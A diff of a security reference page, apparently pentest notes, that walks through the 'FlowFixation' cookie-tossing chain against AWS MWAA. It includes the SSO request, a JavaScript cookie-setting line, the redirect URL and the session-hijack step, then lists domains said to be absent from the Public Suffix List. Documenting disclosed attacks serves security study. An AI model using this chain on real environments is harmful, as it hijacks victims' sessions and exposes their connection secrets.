@@ -26,6 +26,7 @@ If `amazonaws.com` subdomains are not in PSL, JavaScript running on one subdomai
 ### FlowFixation Exploit Chain
 
 1. **Get unauthenticated session cookie**: Request MWAA SSO endpoint to obtain unpopulated session cookie:
+
    ```
    GET /aws_mwaa/aws-console-sso?login=true
    Host: victim-airflow.c3.eu-central-1.airflow.amazonaws.com
@@ -34,15 +35,18 @@ If `amazonaws.com` subdomains are not in PSL, JavaScript running on one subdomai
  Returns `session` cookie that is not yet authenticated.
 
 1. **Toss cookie**: From attacker-controlled subdomain (e.g., API Gateway endpoint also under `.amazonaws.com`), set known session cookie with more specific path for browser priority:
+
    ```javascript
    // Browsers prioritize cookies with more specific paths — this overrides the legitimate cookie
    document.cookie = "session=<known-uuid>; domain=.amazonaws.com; path=/aws_mwaa/login";
    ```
 
 2. **Force SSO login**: Redirect victim to AWS MWAA SSO URL:
+
    ```
    https://eu-central-1.console.aws.amazon.com/mwaa/home?region=eu-central-1#environments/VictimAirflow/sso
    ```
+
  Victim authenticates automatically (if already logged into AWS), but uses attacker's pre-set session cookie.
 
 1. **Hijack session**: attacker uses now-authenticated session cookie to access victim's MWAA web panel, read connection strings, trigger DAGs, and potentially achieve RCE.
@@ -52,6 +56,7 @@ If `amazonaws.com` subdomains are not in PSL, JavaScript running on one subdomai
 These domains were identified as not in PSL at time of disclosure, making them susceptible to cookie tossing across customer subdomains. Check PSL before testing — some have since been added.
 
 **AWS:**
+
 - `airflow.amazonaws.com` (MWAA)
 - `execute-api.$region.amazonaws.com` (API Gateway)
 - `sagemaker.aws`
